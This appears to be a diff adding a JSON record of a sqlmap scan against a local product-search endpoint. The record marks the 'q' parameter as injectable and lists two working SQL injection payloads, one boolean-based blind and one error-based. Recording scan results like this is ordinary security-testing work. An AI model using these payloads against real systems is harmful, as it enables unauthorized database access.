@@ -1,0 +1,17 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:3000/rest/products/search",
+  "param": "q",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 3,
+  "risk": 2,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:",
+  "payloads": [
+    "Type: boolean-based blind",
+    "Payload: q=a%' AND 4467=4467 AND 'vENQ%'='vENQ",
+    "Type: error-based",
+    "Payload: q=a%' AND 3156=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,107,122,113)||(SELECT (CASE WHEN (3156=3156) THEN 1 ELSE 0 END))||CHAR(113,120,98,122,113)) AND 'mlEN%'='mlEN"
+  ]
+}
